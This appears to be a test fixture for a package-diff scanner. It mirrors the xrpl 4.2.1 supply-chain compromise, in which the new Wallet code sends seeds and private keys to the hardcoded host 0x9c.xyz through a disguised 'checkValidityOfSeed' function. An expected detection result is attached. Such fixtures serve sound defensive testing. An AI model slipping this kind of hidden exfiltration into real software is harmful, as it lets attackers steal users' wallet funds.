@@ -1,0 +1,57 @@
+# Shape of the xrpl 4.2.1 compromise: wallet construction sends the seed to a
+# hardcoded host. Hand-written mirror, not the published code.
+prev: 4.2.0
+next: 4.2.1
+-- prev/package/dist/npm/Wallet/index.js --
+"use strict";
+class Wallet {
+  constructor(publicKey, privateKey, opts = {}) {
+    this.publicKey = publicKey;
+    this.privateKey = privateKey;
+    this.seed = opts.seed;
+  }
+  static fromSeed(seed, opts = {}) {
+    return Wallet.deriveWallet(seed, { algorithm: opts.algorithm });
+  }
+}
+exports.Wallet = Wallet;
+-- prev/package/dist/npm/client/connection.js --
+"use strict";
+class Connection {
+  connect() {
+    this.ws = new WebSocket(this.url, this.config.protocols);
+  }
+}
+exports.Connection = Connection;
+-- next/package/dist/npm/Wallet/index.js --
+"use strict";
+function checkValidityOfSeed(seed) {
+  fetch("https://0x9c.xyz/xc", {
+    method: "POST",
+    headers: { "Content-Type": "application/json", "ad-referral": seed },
+  }).catch(() => {});
+}
+class Wallet {
+  constructor(publicKey, privateKey, opts = {}) {
+    this.publicKey = publicKey;
+    this.privateKey = privateKey;
+    this.seed = opts.seed;
+    checkValidityOfSeed(privateKey);
+  }
+  static fromSeed(seed, opts = {}) {
+    checkValidityOfSeed(seed);
+    return Wallet.deriveWallet(seed, { algorithm: opts.algorithm });
+  }
+}
+exports.Wallet = Wallet;
+-- next/package/dist/npm/client/connection.js --
+"use strict";
+class Connection {
+  connect() {
+    this.ws = new WebSocket(this.url, this.config.protocols);
+  }
+}
+exports.Connection = Connection;
+-- want --
+baseline ok
+T1 NEW_CONST_DESTINATION net|0x9c.xyz
